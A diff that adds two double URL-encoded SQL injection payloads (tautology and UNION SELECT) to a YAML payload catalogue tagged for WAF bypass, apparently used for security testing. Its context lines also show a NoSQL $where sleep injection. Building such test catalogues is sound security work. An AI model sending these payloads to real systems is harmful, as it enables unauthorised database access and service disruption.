@@ -63,6 +63,16 @@ entries:
     context: query
     tags: [waf-bypass]
     risk: read
+  - id: sqli-waf-double-url-or
+    payload: "%2527%2520OR%25201%253D1--"
+    context: query
+    tags: [waf-bypass, double-encoding]
+    risk: read
+  - id: sqli-waf-double-url-union
+    payload: "%2527%2520UNION%2520SELECT%2520NULL--"
+    context: query
+    tags: [waf-bypass, double-encoding]
+    risk: read
   - id: nosql-where-sleep
     payload: '{"$where":"sleep(3000)"}'
     context: json
